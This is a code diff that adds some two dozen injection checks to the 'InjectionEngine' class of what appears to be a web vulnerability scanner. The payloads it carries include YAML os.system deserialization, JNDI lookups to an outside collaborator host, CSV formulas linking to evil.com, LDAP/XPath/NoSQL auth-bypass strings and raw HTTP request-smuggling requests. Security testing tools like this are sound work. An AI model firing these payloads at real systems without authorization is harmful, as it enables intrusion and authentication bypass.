@@ -960,6 +960,516 @@ class InjectionEngine:
                 continue
         return findings
 
+    def test_unicode_normalization_bypass(self, url: str, params: list) -> list:
+        findings = []
+        payloads = [
+            {'payload': '%C0%BE', 'decoded': '>', 'desc': 'overlong >'},
+            {'payload': '%C0%AE', 'decoded': '.', 'desc': 'overlong .'},
+            {'payload': '%C0%BC', 'decoded': '<', 'desc': 'overlong <'},
+            {'payload': '%C0%AF', 'decoded': '/', 'desc': 'overlong /'},
+            {'payload': '%E0%80%AF', 'decoded': '/', 'desc': 'overlong / 3-byte'},
+            {'payload': '%F0%80%80%AF', 'decoded': '/', 'desc': 'overlong / 4-byte'},
+        ]
+        for param in params:
+            base = url.split('?')[0] if '?' in url else url
+            for p in payloads:
+                try:
+                    test_url = f"{base}?{param}={p['payload']}"
+                    resp = self.session.get(test_url, timeout=self.timeout, verify=False)
+                    if p['decoded'] in resp.text:
+                        findings.append({
+                            'type': 'Unicode Normalization Bypass',
+                            'url': test_url,
+                            'payload': p['payload'],
+                            'evidence': f'Decoded form "{p["decoded"]}" found in response ({p["desc"]})',
+                            'confidence': 'medium',
+                        })
+                        break
+                except:
+                    continue
+        return findings
+
+    def test_http_method_override(self, url: str, params: list) -> list:
+        findings = []
+        override_headers = [
+            {'X-HTTP-Method-Override': 'PUT'},
+            {'X-HTTP-Method': 'DELETE'},
+            {'X-HTTP-Method-Override': 'PATCH'},
+            {'X-HTTP-Method-Override': 'TRACE'},
+            {'X-HTTP-Method-Override': 'OPTIONS'},
+            {'X-HTTP-Method': 'PUT'},
+        ]
+        base = url.split('?')[0] if '?' in url else url
+        try:
+            original = self.session.get(base, timeout=self.timeout, verify=False)
+        except:
+            return findings
+        for headers in override_headers:
+            try:
+                resp = self.session.get(base, headers=headers, timeout=self.timeout, verify=False)
+                if resp.status_code != original.status_code or len(resp.text) != len(original.text):
+                    findings.append({
+                        'type': 'HTTP Method Override Bypass',
+                        'url': base,
+                        'payload': str(headers),
+                        'evidence': f'Original: {original.status_code}, Override: {resp.status_code}, Length diff: {abs(len(resp.text)-len(original.text))}',
+                        'confidence': 'medium',
+                    })
+                    break
+            except:
+                continue
+        return findings
+
+    def test_multipart_boundary_injection(self, url: str, params: list) -> list:
+        findings = []
+        boundaries = [
+            '----WebKitFormBoundary\r\nInjected: test',
+            'boundary\r\nContent-Disposition: form-data',
+        ]
+        base = url.split('?')[0] if '?' in url else url
+        for boundary in boundaries:
+            try:
+                body = f'--{boundary}\r\nContent-Disposition: form-data; name="test"\r\n\r\nvalue\r\n--{boundary}--\r\n'
+                resp = self.session.post(base, data=body,
+                    headers={'Content-Type': f'multipart/form-data; boundary={boundary}'},
+                    timeout=self.timeout, verify=False)
+                if 'Injected: test' in resp.text or 'Content-Disposition: form-data' in resp.text:
+                    findings.append({
+                        'type': 'Multipart Boundary Injection (CRLF)',
+                        'url': base,
+                        'payload': f'boundary={boundary}',
+                        'evidence': 'CRLF injection via multipart boundary reflected in response',
+                        'confidence': 'high',
+                    })
+                    break
+            except:
+                continue
+        return findings
+
+    def test_yaml_deserialization(self, url: str, params: list) -> list:
+        findings = []
+        yaml_payloads = [
+            '!!python/object:os.system ["id"]',
+            '!!python/object/apply:os.system ["id"]',
+            '!!python/object/apply:subprocess.check_output ["whoami"]',
+        ]
+        for param in params:
+            base = url.split('?')[0] if '?' in url else url
+            for payload in yaml_payloads:
+                try:
+                    test_url = f"{base}?{param}={quote(payload)}"
+                    resp = self.session.get(test_url, timeout=self.timeout, verify=False)
+                    body = resp.text.lower()
+                    if any(x in body for x in ['yaml', 'deserialization', 'constructor', 'os.system', 'subprocess', 'traceback', 'error', 'warning']):
+                        findings.append({
+                            'type': 'YAML Deserialization',
+                            'url': test_url,
+                            'payload': payload,
+                            'evidence': 'YAML deserialization indicator in response',
+                            'confidence': 'high',
+                        })
+                        break
+                    resp = self.session.post(base, data={param: payload},
+                        headers={'Content-Type': 'application/x-yaml'},
+                        timeout=self.timeout, verify=False)
+                    body = resp.text.lower()
+                    if any(x in body for x in ['yaml', 'deserialization', 'constructor', 'os.system', 'subprocess', 'traceback', 'error', 'warning']):
+                        findings.append({
+                            'type': 'YAML Deserialization (POST)',
+                            'url': base,
+                            'payload': payload,
+                            'evidence': 'YAML deserialization indicator in response via POST',
+                            'confidence': 'high',
+                        })
+                        break
+                except:
+                    continue
+        return findings
+
+    def test_json_comment_injection(self, url: str, params: list) -> list:
+        findings = []
+        json_payloads = [
+            '{"test": /* comment */ "value"}',
+            '{"test": "value" /* comment */}',
+            '/* comment */ {"test": "value"}',
+            '{"test": "value"} /* comment */',
+        ]
+        for param in params:
+            base = url.split('?')[0] if '?' in url else url
+            original_resp = None
+            try:
+                original_resp = self.session.get(f"{base}?{param}={quote('{\"test\": \"value\"}')}", timeout=self.timeout, verify=False)
+            except:
+                continue
+            for payload in json_payloads:
+                try:
+                    test_url = f"{base}?{param}={quote(payload)}"
+                    resp = self.session.get(test_url, timeout=self.timeout, verify=False)
+                    if resp.status_code != original_resp.status_code or resp.text != original_resp.text:
+                        findings.append({
+                            'type': 'JSON Comment Injection (Parser Differential)',
+                            'url': test_url,
+                            'payload': payload,
+                            'evidence': f'Different response from baseline (status: {original_resp.status_code} vs {resp.status_code})',
+                            'confidence': 'medium',
+                        })
+                        break
+                except:
+                    continue
+        return findings
+
+    def test_csv_injection(self, url: str, params: list) -> list:
+        findings = []
+        csv_payloads = [
+            '=HYPERLINK("http://evil.com","click")',
+            '+HYPERLINK("http://evil.com","click")',
+            '-HYPERLINK("http://evil.com","click")',
+            '@HYPERLINK("http://evil.com","click")',
+            '=CMD("/C calc")',
+        ]
+        for param in params:
+            base = url.split('?')[0] if '?' in url else url
+            for payload in csv_payloads:
+                try:
+                    test_url = f"{base}?{param}={quote(payload)}"
+                    resp = self.session.get(test_url, timeout=self.timeout, verify=False)
+                    if resp.status_code == 200:
+                        findings.append({
+                            'type': 'CSV Injection (Formula Injection)',
+                            'url': test_url,
+                            'payload': payload,
+                            'evidence': 'Payload accepted - review if used in CSV export',
+                            'confidence': 'low',
+                        })
+                        break
+                except:
+                    continue
+        return findings
+
+    def test_odata_injection(self, url: str, params: list) -> list:
+        findings = []
+        odata_paths = ['/odata', '/api/odata', '/odata.svc', '/api/odata.svc', '/$odata']
+        odata_payloads = [
+            "$filter=1 eq 1",
+            "$filter=1 eq 0",
+            "$orderby=id",
+            "$top=1&$skip=1",
+            "$select=*&$filter=1 eq 1",
+        ]
+        base = url.split('?')[0] if '?' in url else url
+        for path in odata_paths:
+            odata_url = base.rstrip('/') + path
+            for payload in odata_payloads:
+                try:
+                    test_url = f"{odata_url}?{payload}"
+                    resp = self.session.get(test_url, timeout=self.timeout, verify=False)
+                    if resp.status_code == 200:
+                        findings.append({
+                            'type': 'OData Injection',
+                            'url': test_url,
+                            'payload': payload,
+                            'evidence': f'Status {resp.status_code}: OData endpoint accessible',
+                            'confidence': 'medium',
+                        })
+                        break
+                except:
+                    continue
+        return findings
+
+    def _add_finding(self, findings, **kwargs):
+        findings.append(kwargs)
+
+    def _check_nosql_cassandra_injection(self, url, params):
+        findings = []
+        baseline = None
+        try:
+            base = url.split('?')[0] if '?' in url else url
+            baseline = self.session.get(base, timeout=self.timeout, verify=False)
+        except:
+            pass
+        payloads = [
+            "' OR '1'='1' ALLOW FILTERING",
+            "admin' OR '1'='1'--",
+        ]
+        for param in params[:4]:
+            for payload in payloads:
+                try:
+                    base = url.split('?')[0] if '?' in url else url
+                    test_url = f"{base}?{param}={quote(payload)}"
+                    resp = self.session.get(test_url, timeout=self.timeout, verify=False)
+                    if baseline and (len(resp.text) != len(baseline.text) or resp.status_code != baseline.status_code):
+                        self._add_finding(findings, type='NoSQL Injection (Cassandra CQL)', param=param, payload=payload,
+                            evidence=f'Response differed from baseline (status: {baseline.status_code} vs {resp.status_code}, length diff: {abs(len(resp.text)-len(baseline.text))})',
+                            url=test_url, confidence='high', severity='CRITICAL')
+                        break
+                    resp2 = self._test_via_post(url, param, payload)
+                    if resp2 and baseline and (len(resp2.text) != len(baseline.text) or resp2.status_code != baseline.status_code):
+                        self._add_finding(findings, type='NoSQL Injection (Cassandra CQL POST)', param=param, payload=payload,
+                            evidence='Response differed from baseline via POST',
+                            url=url, confidence='high', severity='CRITICAL')
+                        break
+                except:
+                    continue
+        return findings
+
+    def _check_nosql_couchdb_injection(self, url, params):
+        findings = []
+        base = url.split('?')[0] if '?' in url else url
+        try:
+            test_url = f"{base}?username[$gt]=&password[$gt]="
+            resp = self.session.get(test_url, timeout=self.timeout, verify=False)
+            if resp.status_code == 200 and len(resp.text) > 100:
+                self._add_finding(findings, type='NoSQL Injection (CouchDB)', param='query', payload='username[$gt]=&password[$gt]=',
+                    evidence='Status 200 with data returned from $gt query',
+                    url=test_url, confidence='high', severity='CRITICAL')
+        except:
+            pass
+        json_payload = {"username": {"$gt": ""}, "password": {"$gt": ""}}
+        try:
+            resp = self.session.post(base, json=json_payload, timeout=self.timeout, verify=False)
+            if resp.status_code == 200 and len(resp.text) > 100:
+                self._add_finding(findings, type='NoSQL Injection (CouchDB JSON)', param='body', payload=str(json_payload),
+                    evidence='JSON POST with $gt returned data',
+                    url=base, confidence='high', severity='CRITICAL')
+        except:
+            pass
+        return findings
+
+    def _check_jndi_injection(self, url, params):
+        findings = []
+        jndi_payloads = [
+            '${jndi:ldap://${hostName}.burpcollaborator.net/a}',
+            '${jndi:ldap://127.0.0.1:1389/a}',
+            '${jndi:rmi://127.0.0.1:1099/a}',
+        ]
+        inject_headers = ['User-Agent', 'X-Forwarded-For']
+        base = url.split('?')[0] if '?' in url else url
+        for payload in jndi_payloads:
+            for header in inject_headers:
+                try:
+                    start = time.time()
+                    resp = self.session.get(base, headers={header: payload}, timeout=min(self.timeout + 5, 20), verify=False)
+                    elapsed = time.time() - start
+                    if elapsed > 10:
+                        self._add_finding(findings, type='JNDI Injection', param=header, payload=payload,
+                            evidence=f'Response time {elapsed:.1f}s > 10s, possible LDAP callback',
+                            url=base, confidence='high', severity='CRITICAL')
+                        break
+                except:
+                    continue
+            if findings:
+                break
+        for param in params[:2]:
+            for payload in jndi_payloads[:1]:
+                try:
+                    test_url = f"{base}?{param}={quote(payload)}"
+                    start = time.time()
+                    resp = self.session.get(test_url, timeout=min(self.timeout + 5, 20), verify=False)
+                    elapsed = time.time() - start
+                    if elapsed > 10:
+                        self._add_finding(findings, type='JNDI Injection (Query Param)', param=param, payload=payload,
+                            evidence=f'Response time {elapsed:.1f}s > 10s via query param',
+                            url=test_url, confidence='high', severity='CRITICAL')
+                        break
+                except:
+                    continue
+        return findings
+
+    def _check_dns_rebinding(self, url, params):
+        findings = []
+        parsed = urlparse(url)
+        base = f'{parsed.scheme}://{parsed.netloc}'
+        host_payloads = [
+            '0x7f000001',
+            '2130706433',
+            '0177.0.0.1',
+        ]
+        try:
+            baseline = self.session.get(base, timeout=self.timeout, verify=False)
+        except:
+            baseline = None
+        for host in host_payloads:
+            try:
+                resp = self.session.get(base, headers={'Host': host}, timeout=self.timeout, verify=False)
+                if baseline and (resp.status_code != baseline.status_code or resp.text != baseline.text):
+                    self._add_finding(findings, type='DNS Rebinding', param='Host header', payload=host,
+                        evidence=f'Different response from baseline (status: {baseline.status_code} vs {resp.status_code})',
+                        url=base, confidence='high', severity='HIGH')
+                    break
+            except:
+                continue
+        return findings
+
+    def _check_ldap_injection(self, url, params):
+        findings = []
+        payloads = [
+            '*)(uid=*))(|(uid=*',
+            '*)(|(password=*))',
+            'admin*))(|(userPassword=*',
+        ]
+        for param in params:
+            base = url.split('?')[0] if '?' in url else url
+            for payload in payloads:
+                try:
+                    test_url = f"{base}?{param}={quote(payload)}"
+                    resp = self.session.get(test_url, timeout=self.timeout, verify=False)
+                    body_lower = resp.text.lower()
+                    if resp.status_code == 200 and ('ldap' in body_lower or 'javax.naming' in body_lower or 'namingexception' in body_lower):
+                        self._add_finding(findings, type='LDAP Injection', param=param, payload=payload,
+                            evidence='LDAP/javax.naming error in response',
+                            url=test_url, confidence='high', severity='CRITICAL')
+                        break
+                except:
+                    continue
+        auth_paths = ['/login', '/auth', '/signin', '/authenticate']
+        base = url.split('?')[0] if '?' in url else url
+        for path in auth_paths:
+            auth_url = base.rstrip('/') + path
+            try:
+                baseline = self.session.post(auth_url, data={'username': 'fake', 'password': 'fake'}, timeout=self.timeout, verify=False)
+                if baseline.status_code in (401, 403):
+                    for payload in payloads:
+                        try:
+                            resp = self.session.post(auth_url, data={'username': payload, 'password': payload}, timeout=self.timeout, verify=False)
+                            if resp.status_code == 200:
+                                self._add_finding(findings, type='LDAP Injection (Auth Bypass)', param='username/password', payload=payload,
+                                    evidence=f'Auth bypass: {baseline.status_code} -> 200 on {path}',
+                                    url=auth_url, confidence='high', severity='CRITICAL')
+                                break
+                        except:
+                            continue
+            except:
+                continue
+        return findings
+
+    def _check_xpath_injection(self, url, params):
+        findings = []
+        payload_pairs = [
+            ("' or '1'='1", "' or '1'='1' and '1'='2"),
+        ]
+        extra_payloads = [
+            "' and count(/*)>0 and '1'='1",
+        ]
+        common_params = ['search', 'query', 'id', 'name']
+        targets = list(set(params + common_params))[:6]
+        for param in targets:
+            base = url.split('?')[0] if '?' in url else url
+            for true_payload, false_payload in payload_pairs:
+                try:
+                    true_url = f"{base}?{param}={quote(true_payload)}"
+                    false_url = f"{base}?{param}={quote(false_payload)}"
+                    r_true = self.session.get(true_url, timeout=self.timeout, verify=False)
+                    r_false = self.session.get(false_url, timeout=self.timeout, verify=False)
+                    if r_true.text != r_false.text or abs(len(r_true.text) - len(r_false.text)) > 30:
+                        self._add_finding(findings, type='XPath Injection', param=param, payload=f'{true_payload} vs {false_payload}',
+                            evidence=f'Response diff between true/false: {abs(len(r_true.text)-len(r_false.text))}b',
+                            url=base, confidence='high', severity='HIGH')
+                        break
+                except:
+                    continue
+            if not findings:
+                for payload in extra_payloads:
+                    try:
+                        test_url = f"{base}?{param}={quote(payload)}"
+                        resp = self.session.get(test_url, timeout=self.timeout, verify=False)
+                        if resp.status_code == 200:
+                            self._add_finding(findings, type='XPath Injection', param=param, payload=payload,
+                                evidence='Count query returned results',
+                                url=test_url, confidence='medium', severity='HIGH')
+                            break
+                    except:
+                        continue
+        return findings
+
+    def _check_xslt_injection(self, url, params):
+        findings = []
+        base = url.split('?')[0] if '?' in url else url
+        xslt_paths = ['/xslt/', '/transform/']
+        xslt_files = ['test.xsl', 'transform.xslt', 'style.xsl']
+        for path in xslt_paths:
+            for f in xslt_files:
+                try:
+                    test_url = base.rstrip('/') + path + f
+                    resp = self.session.get(test_url, timeout=self.timeout, verify=False)
+                    if resp.status_code == 200 and len(resp.text) > 10:
+                        self._add_finding(findings, type='XSLT Injection (File Discovery)', param='path', payload=test_url,
+                            evidence=f'XSLT file accessible at {path}{f}',
+                            url=test_url, confidence='medium', severity='HIGH')
+                        break
+                except:
+                    continue
+        xslt_payload = '<?xml version="1.0"?><xsl:stylesheet version="1.0" xmlns:xsl="http://www.w3.org/1999/XSL/Transform"><xsl:template match="/"><xsl:value-of select="system-property(\'os.name\')"/></xsl:template></xsl:stylesheet>'
+        try:
+            resp = self.session.post(base, data=xslt_payload,
+                headers={'Content-Type': 'application/xslt+xml'},
+                timeout=self.timeout, verify=False)
+            body = resp.text.lower()
+            if any(x in body for x in ['windows', 'linux', 'os name', 'system-property', 'sun.os', 'os.name']):
+                self._add_finding(findings, type='XSLT Injection', param='body', payload='XSLT transform with os.name',
+                    evidence='OS info in response via system-property',
+                    url=base, confidence='high', severity='HIGH')
+        except:
+            pass
+        return findings
+
+    def _check_http_smuggling_content_type(self, url, params=None):
+        findings = []
+        try:
+            parsed = urlparse(url)
+            host = parsed.netloc.split(':')[0]
+            port = parsed.port or (443 if parsed.scheme == 'https' else 80)
+            import socket as _sock, ssl as _ssl
+            def _connect():
+                s = _sock.socket()
+                s.settimeout(6)
+                s.connect((host, port))
+                if parsed.scheme == 'https':
+                    ctx = _ssl.create_default_context()
+                    ctx.check_hostname = False
+                    ctx.verify_mode = _ssl.CERT_NONE
+                    s = ctx.wrap_socket(s, server_hostname=host)
+                return s
+            s = _connect()
+            body_chunked = '0\r\n\r\nX'
+            payload_cl_te = (
+                f'POST / HTTP/1.1\r\n'
+                f'Host: {host}\r\n'
+                f'Content-Length: {len(body_chunked)}\r\n'
+                f'Transfer-Encoding: chunked\r\n'
+                f'\r\n'
+                f'{body_chunked}'
+            )
+            s.send(payload_cl_te.encode())
+            resp = s.recv(4096).decode(errors='ignore')
+            s.close()
+            status_line = resp.split('\r\n')[0] if resp else ''
+            if any(str(s) in status_line for s in [400, 502]):
+                self._add_finding(findings, type='HTTP Smuggling (CL.TE)', param='Transfer-Encoding/Content-Length', payload='CL.TE with chunked body',
+                    evidence=f'Server returned {status_line} indicating differential parsing',
+                    url=url, confidence='high', severity='HIGH')
+            s = _connect()
+            payload_te_cl = (
+                f'POST / HTTP/1.1\r\n'
+                f'Host: {host}\r\n'
+                f'Content-Length: 3\r\n'
+                f'Transfer-Encoding: chunked\r\n'
+                f'\r\n'
+                f'8\r\n'
+                f'GET /404\r\n'
+                f'0\r\n'
+                f'\r\n'
+            )
+            s.send(payload_te_cl.encode())
+            resp = s.recv(4096).decode(errors='ignore')
+            s.close()
+            if '404' in resp or 'Not Found' in resp:
+                self._add_finding(findings, type='HTTP Smuggling (TE.CL)', param='Transfer-Encoding/Content-Length', payload='TE.CL with smuggled GET /404',
+                    evidence='Smuggled request triggered 404 response (TE.CL)',
+                    url=url, confidence='high', severity='HIGH')
+        except:
+            pass
+        return findings
+
     def test_all_payloads(self, url: str, params: list) -> list:
         all_findings = []
 
@@ -978,7 +1488,22 @@ class InjectionEngine:
             ('CRLF Injection', self.test_crlf),
             ('Prototype Pollution', self.test_prototype_pollution),
             ('Race Condition', self.test_race_condition),
+            ('Unicode Normalization Bypass', self.test_unicode_normalization_bypass),
+            ('HTTP Method Override', self.test_http_method_override),
+            ('Multipart Boundary Injection', self.test_multipart_boundary_injection),
+            ('YAML Deserialization', self.test_yaml_deserialization),
+            ('JSON Comment Injection', self.test_json_comment_injection),
+            ('CSV Injection', self.test_csv_injection),
+            ('OData Injection', self.test_odata_injection),
             ('Host Header Injection', self.test_host_header_injection),
+            ('all', self._check_nosql_cassandra_injection),
+            ('all', self._check_nosql_couchdb_injection),
+            ('all', self._check_jndi_injection),
+            ('all', self._check_dns_rebinding),
+            ('all', self._check_ldap_injection),
+            ('all', self._check_xpath_injection),
+            ('all', self._check_xslt_injection),
+            ('all', self._check_http_smuggling_content_type),
         ]
 
         executor = ThreadPoolExecutor(max_workers=6)
